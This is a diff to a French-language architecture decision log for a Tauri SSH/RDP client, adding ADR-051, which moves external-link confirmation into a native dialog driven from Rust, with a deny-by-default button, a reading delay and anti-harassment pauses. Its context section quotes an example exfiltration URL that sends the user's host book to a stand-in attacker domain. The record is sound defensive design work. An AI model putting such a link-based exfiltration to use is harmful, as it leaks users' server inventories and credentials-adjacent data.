@@ -51,6 +51,7 @@ Format : statut, contexte, décision, alternatives écartées, conséquences.
 | 044 | RDP intégré : moteur IronRDP dans un processus séparé | Acceptée, prise en autonomie, à relire |
 | 045 | Mises à jour intégrées, vérifiées à la demande et signées | Acceptée, prise en autonomie, à relire |
 | 046 | Presse-papiers RDP désactivé par défaut | Acceptée, prise en autonomie, à relire |
+| 051 | Confirmation des liens externes par le cœur (fenêtre native) | Acceptée, prise en autonomie, à relire |
 
 ---
 
@@ -795,4 +796,26 @@ Format : statut, contexte, décision, alternatives écartées, conséquences.
 **Conséquences** :
 - Une version antérieure de Younji refuse (proprement) un coffre ou une sauvegarde dont un hôte porte une clé ou un mot de passe propres (`deny_unknown_fields`).
 - La clé FIDO2 (AUTH-04) reste réservée aux identités.
+
+## ADR-051 — Confirmation des liens externes par le cœur (fenêtre native)
+**Statut** : Acceptée (11/12/2026) — prise en autonomie, à relire par le porteur. Remplace la partie « confirmation » d'ADR-022 (schémas, Ctrl+clic et revalidation inchangés).
+**Contexte** : l'audit de sécurité (P0) relève que la confirmation d'ouverture d'un lien était affichée par l'interface (`LinkConfirmDialog`), et seulement pour les liens OSC 8. Or `open_external_url` est accordée à la fenêtre principale : une dépendance npm compromise (menace M4) peut l'appeler directement et ouvrir `https://attaquant.example/?d=<carnet d'hôtes>` dans le navigateur, sans aucune fenêtre. C'est le seul canal de sortie réseau de la WebView (la CSP bloque `fetch` hors IPC, la garde de navigation bloque les pages distantes).
+**Décision** :
+- `open_external_url` ne fait plus confiance à l'interface : après la revalidation (ADR-022), le **cœur affiche lui-même une confirmation native** (`tauri-plugin-dialog` piloté depuis Rust, aucune permission `dialog:` accordée à l'interface). Elle montre le **site** (hôte en punycode) et **l'adresse complète normalisée** (ASCII uniquement : caractères invisibles et bidirectionnels encodés). Seul le bouton « Ouvrir dans le navigateur » vaut accord ; tout autre résultat refuse.
+- **Bouton par défaut qui refuse** : boutons « Ne pas ouvrir » / « Ouvrir dans le navigateur » / « Fermer » (`YesNoCancelCustom`). Sous Windows, TaskDialog donne le focus au premier bouton sans réglage possible : Entrée ou Espace, tapés dans le terminal au moment où un script fait surgir la fenêtre, tombent donc sur « Ne pas ouvrir ». Échap et la fermeture sont rapportés comme le troisième bouton (« Fermer »), qui refuse aussi (Windows et GTK).
+- **Délai de lecture** : un « Ouvrir » donné moins de 2 s après la demande d'affichage vaut refus. Le délai est mesuré avant l'apparition réelle (rfd ne la signale pas), d'où une marge large.
+- **Anti-harcèlement** : une seule confirmation à la fois (`url.busy`) et une pause croissante après chaque refus consécutif (3 s, 10 s, 30 s, puis 60 s), remise à zéro par un accord, pour qu'un script ne puisse pas enchaîner les fenêtres jusqu'à obtenir un clic par lassitude.
+- La confirmation s'applique à **tous** les liens (texte détecté et OSC 8). La fenêtre de l'interface est supprimée (une seule confirmation, celle qu'on ne peut pas contourner).
+- La langue de la confirmation est un indice de l'interface réduit à un choix fermé (`fr` / `en`, français par défaut) : elle ne peut injecter aucun texte.
+- Garde-fou de test : aucune permission `opener:`, `dialog:`, `shell:` ni `clipboard-manager:` dans les capabilities, et aucun plugin opener/shell dans `src-tauri/Cargo.toml` ni `package.json`.
+**Alternatives écartées** :
+- Garder la confirmation dans l'interface : contournable par construction (le script appelle la commande directement).
+- Une seconde fenêtre Tauri pour confirmer : elle chargerait le même bundle JavaScript, donc la même dépendance compromise.
+- Deux boutons inversés (`OkCancelCustom` avec « Annuler » en premier) : le plugin rapporte Échap comme le second bouton, ce qui ouvrirait le lien.
+- Compter sur le seul délai de lecture avec « Ouvrir » par défaut (première version de cette PR, écartée en revue) : un script peut déclencher la fenêtre pendant une longue frappe, l'Espace suivant arrivant après le délai.
+- Supprimer purement l'ouverture des liens : régression fonctionnelle (SSH-05).
+**Conséquences** :
+- Un Ctrl+clic sur un lien demande toujours une confirmation (auparavant, les liens du texte s'ouvraient directement).
+- Le risque résiduel est l'ingénierie sociale : un utilisateur qui accepte sans lire. La fenêtre met le site en avant pour le limiter.
+- La logique (validation, délai, garde) reste dans `src-tauri/src/commands/url.rs`, à côté de la commande existante : elle dépend du plugin de dialogue et n'a pas d'usage hors de l'application.
 
